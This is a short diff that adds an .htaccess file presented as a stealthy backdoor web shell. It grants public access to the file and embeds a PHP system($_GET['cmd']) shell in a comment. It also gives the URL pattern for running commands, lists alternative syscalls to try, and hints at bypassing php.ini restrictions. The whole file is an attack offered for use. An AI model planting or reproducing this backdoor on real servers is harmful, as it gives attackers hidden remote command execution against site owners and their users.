@@ -1,0 +1,13 @@
+# htaccess backdoor shell
+# this is relatively stealthy compared to a typical webshell
+# overriding deny rule
+# making htaccess accessible from the internet
+# without this you'll get a HTTP 403
+Require all granted
+# Make the server treat .htaccess file as .php file
+# <?php system($_GET['cmd']); ?>
+# To execute commands you would navigate to:
+# http://vulnerable.com/.htaccess?cmd=YourCommand
+# If system(); isnt working then try other syscalls
+# e.g. passthru(); shell_exec(); etc
+# If you still cant execute syscalls, try bypassing php.ini via htaccess
